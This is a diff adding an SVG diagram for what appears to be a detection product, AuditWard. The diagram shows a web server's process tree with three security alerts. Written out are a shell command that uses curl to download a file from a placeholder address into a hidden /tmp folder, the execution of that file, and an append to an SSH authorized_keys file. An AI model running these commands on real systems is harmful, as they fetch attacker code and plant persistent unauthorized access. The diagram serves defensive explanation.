@@ -1,0 +1,35 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1200 492" width="1200" height="492" role="img" aria-labelledby="t d">
+<title id="t">Three alerts on one attack</title>
+<desc id="d">A Node server starts a shell that downloads a file, the file runs from /tmp, and it writes to authorized_keys. AuditWard marks each step with a severity.</desc>
+<rect x=".5" y=".5" width="1199" height="491" rx="6" fill="#fff" stroke="#c8cacc"/>
+<path d="M0 60H790M790.5 0V492" stroke="#e3e5e6"/>
+<text x="28" y="37" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="16" fill="#4b5565">web-01, process tree</text>
+<text x="818" y="37" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="16" fill="#4b5565">Alerts</text>
+<text x="28" y="118" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#6b7280">1042</text>
+<text x="100" y="118" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#141a26" xml:space="preserve"><tspan font-weight="600">node</tspan> /srv/shop/server.js</text>
+<text x="344" y="118" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#6b7280">listens on 0.0.0.0:3000</text>
+<path d="M110 130V204H126" fill="none" stroke="#b6bbc2" stroke-width="1.5"/>
+<text x="28" y="210" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#6b7280">5127</text>
+<text x="134" y="210" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#141a26" xml:space="preserve"><tspan font-weight="600">sh</tspan> -c &quot;curl -s http://203.0.113.9/a -o /tmp/.x/a&quot;</text>
+<path d="M134 216H577" stroke="#d9402b" stroke-width="2"/>
+<circle cx="591" cy="205" r="4.5" fill="#d9402b"/><path d="M591 205H808" stroke="#d9402b" stroke-width="2"/>
+<text x="818" y="210" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" font-weight="600" fill="#b4321f">High</text>
+<text x="818" y="232" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="17" font-weight="600" fill="#141a26">Shell started by a network service</text>
+<text x="818" y="253" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" fill="#4b5565">A web server has no reason to open a shell.</text>
+<path d="M110 130V296H126" fill="none" stroke="#b6bbc2" stroke-width="1.5"/>
+<text x="28" y="302" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#6b7280">5133</text>
+<text x="134" y="302" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#141a26" xml:space="preserve"><tspan font-weight="600">/tmp/.x/a</tspan> </text>
+<path d="M134 308H215" stroke="#e09a1a" stroke-width="2"/>
+<circle cx="229" cy="297" r="4.5" fill="#e09a1a"/><path d="M229 297H808" stroke="#e09a1a" stroke-width="2"/>
+<text x="818" y="302" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" font-weight="600" fill="#8a5500">Medium</text>
+<text x="818" y="324" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="17" font-weight="600" fill="#141a26">Program run from a temporary folder</text>
+<text x="818" y="345" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" fill="#4b5565">It was downloaded a second ago.</text>
+<path d="M144 314V388H160" fill="none" stroke="#b6bbc2" stroke-width="1.5"/>
+<text x="28" y="394" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#6b7280">5140</text>
+<text x="168" y="394" font-family="ui-monospace,SFMono-Regular,Menlo,Consolas,monospace" font-size="15" fill="#141a26" xml:space="preserve"><tspan font-weight="600">tee</tspan> -a /home/shop/.ssh/authorized_keys</text>
+<path d="M168 400H512" stroke="#d9402b" stroke-width="2"/>
+<circle cx="526" cy="389" r="4.5" fill="#d9402b"/><path d="M526 389H808" stroke="#d9402b" stroke-width="2"/>
+<text x="818" y="394" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" font-weight="600" fill="#b4321f">High</text>
+<text x="818" y="416" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="17" font-weight="600" fill="#141a26">Write to a credential file</text>
+<text x="818" y="437" font-family="-apple-system,BlinkMacSystemFont,Segoe UI,Helvetica,Arial,sans-serif" font-size="15" fill="#4b5565">Somebody else can now log in.</text>
+</svg>
